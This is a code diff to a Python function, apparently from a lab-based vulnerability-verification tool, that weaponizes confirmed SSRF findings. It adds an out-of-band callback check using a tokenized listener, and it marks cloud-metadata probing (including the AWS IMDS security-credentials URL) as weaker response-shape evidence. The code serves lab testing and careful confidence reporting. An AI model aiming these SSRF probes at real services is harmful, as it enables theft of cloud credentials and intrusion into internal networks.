@@ -979,7 +979,27 @@ def _weaponize_ssti(boot, res, step_fn) -> dict:
 
 
 def _weaponize_ssrf(boot, res, step_fn) -> dict:
-    """Probe internal network via confirmed SSRF: cloud metadata, localhost services."""
+    """Probe internal network via confirmed SSRF: real OOB callback first, cloud
+    metadata/localhost response-shape matching second.
+
+    Evidence tiers (never conflated — see _SSRF_CONFIRMED / _SSRF_SHAPE_ONLY below):
+
+    1. STRONG — real out-of-band callback: a throwaway listener container is joined
+       to the SAME Docker network as the live lab (boot.lab.start_listener(), the
+       exact mechanism verify_wordpress_ssrf/verify_generic_ssrf/directusverify.py/
+       ghostverify.py already use to reach verified=True in the first place) and the
+       SSRF parameter is pointed at it with a fresh random token. If the token shows
+       up in the listener's log, the TARGET SERVER made a genuine outbound request —
+       proof independent of anything the target's own response body says.
+
+    2. WEAK — response-shape matching: probing well-known cloud-metadata/localhost
+       URLs and checking whether the response body merely *looks like* metadata
+       (contains "ami-id", "computeMetadata", etc.). This is kept as a secondary,
+       clearly-labeled signal because it is still useful context, but it is NOT
+       proof of a real outbound request: an app could return similarly-shaped JSON
+       (an error page, a WAF block page, a proxied/cached body) without the server
+       ever having reached that URL. Never presented with the same confidence as #1.
+    """
     ev = res.evidence
     endpoint = ev.get("endpoint") or ev.get("ep", "")
     param = (ev.get("url_param") or ev.get("parametro_ganador") or ev.get("param") or "")
@@ -991,6 +1011,50 @@ def _weaponize_ssrf(boot, res, step_fn) -> dict:
         return {"technique": "ssrf_probe", "data": {}, "impact": "",
                 "error": "missing endpoint or param in evidence"}
 
+    # --- Tier 1 (strong): real OOB callback, reusing the lab's existing SSRF-
+    # confirmation infra instead of inventing new listener infrastructure.
+    #
+    # IMPORTANT: by the time weaponization runs, res.verified is already True for SSRF
+    # only because verify_wordpress_ssrf/verify_generic_ssrf/verify_drupal_ssrf/
+    # verify_joomla_ssrf already called lab.start_listener() and got a token-in-log hit
+    # during verification itself -- that same container (fixed name
+    # "binoracle-<tool>verify-<tag>-ssrf") is still alive here (weaponization runs BEFORE
+    # lab teardown) and is already recorded on lab.listener. Calling lab.start_listener()
+    # again unconditionally would try `docker run --name <same name>` a second time, which
+    # fails with "name already in use" and silently returns None -- making this whole tier
+    # dead code in the common case. So: reuse the existing listener when present, and only
+    # fall back to creating a fresh one if, for some reason, none exists yet.
+    confirmed_real_request = False
+    callback_token = ""
+    callback_log = ""
+    lab = getattr(boot, "lab", None)
+    if lab is not None and hasattr(lab, "listener_log"):
+        try:
+            listener = getattr(lab, "listener", None)
+            if not listener and hasattr(lab, "start_listener"):
+                listener = lab.start_listener()
+            if listener:
+                import secrets as _ssrf_secrets
+                import time as _ssrf_time
+                callback_token = _ssrf_secrets.token_hex(8)
+                callback_url = f"http://{listener}:8080/binoracle-ssrf-{callback_token}"
+                p = {param: callback_url}
+                _send(boot, method, endpoint,
+                      params=p if method.upper() == "GET" else None,
+                      data=p if method.upper() != "GET" else None)
+                for _ in range(10):
+                    _ssrf_time.sleep(1)
+                    callback_log = lab.listener_log() or ""
+                    if callback_token in callback_log:
+                        confirmed_real_request = True
+                        break
+                _step(step_fn,
+                      f"SSRF OOB callback {'RECEIVED (real outbound request confirmed)' if confirmed_real_request else 'NOT received in 10s'} "
+                      f"(token={callback_token})")
+        except Exception as _cb_exc:
+            _step(step_fn, f"SSRF callback-listener attempt failed (non-fatal): {_cb_exc}")
+
+    # --- Tier 2 (weak): cloud-metadata / localhost response-shape matching.
     # Ordered by impact: AWS IMDSv1 → GCP → Azure → localhost → docker socket
     probe_targets = [
         ("aws_imds_v1", "http://169.254.169.254/latest/meta-data/iam/security-credentials/"),
@@ -1017,30 +1081,70 @@ def _weaponize_ssrf(boot, res, step_fn) -> dict:
                                         "computeMetadata", "subscriptionId", "instanceType")):
                 found[label] = {"url": target_url, "status": r.status_code,
                                  "snippet": body[:200]}
-                _step(step_fn, f"SSRF cloud metadata confirmed: {label} → {body[:80]!r}")
+                _step(step_fn, f"SSRF cloud metadata-shaped response: {label} → {body[:80]!r}")
             # Localhost services
             elif "localhost" in target_url and len(body) > 20:
                 found[label] = {"url": target_url, "status": r.status_code,
                                  "snippet": body[:200]}
-                _step(step_fn, f"SSRF internal service reachable: {label}")
+                _step(step_fn, f"SSRF internal service reachable (shape match): {label}")
+
+    data = {"probed": found}
+    if callback_token:
+        data["callback_confirmed"] = confirmed_real_request
+        data["callback_token"] = callback_token
+        if callback_log:
+            data["callback_log"] = callback_log[:300]
+
+    if confirmed_real_request:
+        impact = (
+            "SSRF CONFIRMED via real out-of-band callback — the server itself made a "
+            f"genuine outbound HTTP request to an attacker-controlled listener "
+            f"(token {callback_token!r} received in listener log)"
+        )
+        if found:
+            shape_parts = [f"{label}" for label in found]
+            impact += (
+                "; additionally, cloud-metadata/localhost-shaped responses were also "
+                f"observed ({', '.join(shape_parts)}) — secondary, response-shape-only "
+                f"signal, not independently OOB-confirmed"
+            )
+        return {
+            "technique": "ssrf_callback_confirmed",
+            "data": data,
+            "impact": impact,
+            "confidence": "confirmed_real_request",
+        }
 
     if found:
         impact_parts = []
         for label, _info in found.items():
             if "aws" in label or "gcp" in label or "azure" in label:
-                impact_parts.append(f"cloud metadata accessible ({label})")
+                impact_parts.append(f"cloud metadata-shaped response ({label})")
             else:
-                impact_parts.append(f"internal service reachable ({label})")
+                impact_parts.append(f"internal-service-shaped response ({label})")
+        impact = (
+            "SSRF impact UNCONFIRMED by real callback (" +
+            ("listener setup/relay failed" if not callback_token
+             else "no token received back at the listener") +
+            ") — response merely LOOKS like " + "; ".join(impact_parts) + ". "
+            "This is weaker, response-shape-only evidence: the target app could in "
+            "theory return similarly-shaped content without ever making the outbound "
+            "request, so this must NOT be treated as equivalent to a proven live SSRF."
+        )
         return {
             "technique": "ssrf_probe",
-            "data": {"probed": found},
-            "impact": "; ".join(impact_parts),
+            "data": data,
+            "impact": impact,
+            "confidence": "metadata_shape_match_only",
         }
+
     return {
         "technique": "ssrf_probe",
-        "data": {},
+        "data": data,
         "impact": "",
-        "error": "SSRF probes sent but no metadata or internal service responses found",
+        "confidence": "unconfirmed",
+        "error": "SSRF probes sent but no OOB callback received and no metadata/internal "
+                 "service responses found",
     }
 
 
